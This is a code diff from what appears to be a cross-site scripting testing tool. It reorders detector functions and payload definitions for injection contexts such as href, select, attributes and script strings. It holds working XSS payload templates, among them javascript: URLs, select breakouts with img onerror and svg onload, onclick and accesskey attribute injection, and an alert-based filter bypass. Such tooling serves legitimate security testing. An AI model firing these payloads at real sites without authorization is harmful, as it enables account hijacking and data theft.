@@ -22,24 +22,24 @@ def _in_text(dom: str) -> bool:
     return bool(re.search(r'>[^<>]*' + MARKER, dom))
 
 
-def _in_attr(dom: str) -> bool:
-    return bool(re.search(r'=["\'][^"\'<>]*' + MARKER, dom))
-
-
 def _in_href(dom: str) -> bool:
     return bool(re.search(r'href\s*=\s*["\'][^"\'<>]*' + MARKER, dom))
+
+
+def _in_attr(dom: str) -> bool:
+    return bool(re.search(r'=["\'][^"\'<>]*' + MARKER, dom))
 
 
 def _in_select(dom: str) -> bool:
     return bool(re.search(r'(?is)<select\b[^>]*>(?:(?!</select>).)*' + MARKER, dom))
 
 
-def _in_script(dom: str) -> bool:
-    return bool(re.search(r'(?is)<script\b[^>]*>(?:(?!</script>).)*' + MARKER, dom))
-
-
 def _in_template(dom: str) -> bool:
     return bool(re.search(r'`[^`]*' + MARKER, dom))
+
+
+def _in_script(dom: str) -> bool:
+    return bool(re.search(r'(?is)<script\b[^>]*>(?:(?!</script>).)*' + MARKER, dom))
 
 
 def _ng_app(dom: str) -> bool:
@@ -55,6 +55,11 @@ CSP = Context(
     "csp",
     ["<script>{js}</script>"],
     _in_text,
+)
+HREF = Context(
+    "href",
+    ["javascript:{js}"],
+    _in_href,
 )
 ATTRIBUTE = Context(
     "attribute",
@@ -72,9 +77,11 @@ ACCESSKEY = Context(
     ["'accesskey='x'onclick='{js}", '"accesskey="x"onclick="{js}'],
     _in_attr,
 )
-ONCLICK = Context(
-    "onclick",
-    ["https://x?&apos;-{js}-&apos;", "https://x?&apos;;{js}//"],
+SELECT = Context(
+    "select",
+    ['"></select><img src=1 onerror={js}>', '"></select><svg onload={js}>', '"></select><script>{js}</script>',
+     "'></select><img src=1 onerror={js}>", "'></select><svg onload={js}>", "'></select><script>{js}</script>"],
+    _in_select,
 )
 TEMPLATE_LITERAL = Context(
     "template-literal",
@@ -84,17 +91,6 @@ TEMPLATE_LITERAL = Context(
 JS_URL = Context(
     "js-url",
     ["'}},x=x=>{{throw/**/onerror=alert,1337}},toString=x,window+'',{{x:'"],
-)
-HREF = Context(
-    "href",
-    ["javascript:{js}"],
-    _in_href,
-)
-SELECT = Context(
-    "select",
-    ['"></select><img src=1 onerror={js}>', '"></select><svg onload={js}>', '"></select><script>{js}</script>',
-     "'></select><img src=1 onerror={js}>", "'></select><svg onload={js}>", "'></select><script>{js}</script>"],
-    _in_select,
 )
 SCRIPT_STRING = Context(
     "script-string",
@@ -126,6 +122,10 @@ SVG_ANIMATE = Context(
 CUSTOM_TAG = Context(
     "custom-tag",
     ["<xss id=x onfocus={js} tabindex=1>"],
+)
+ONCLICK = Context(
+    "onclick",
+    ["https://x?&apos;-{js}-&apos;", "https://x?&apos;;{js}//"],
 )
 
 CANDIDATES = [HTML_TEXT, CSP, HREF, ATTRIBUTE, ATTRIBUTE_EVENT, ACCESSKEY, SELECT,
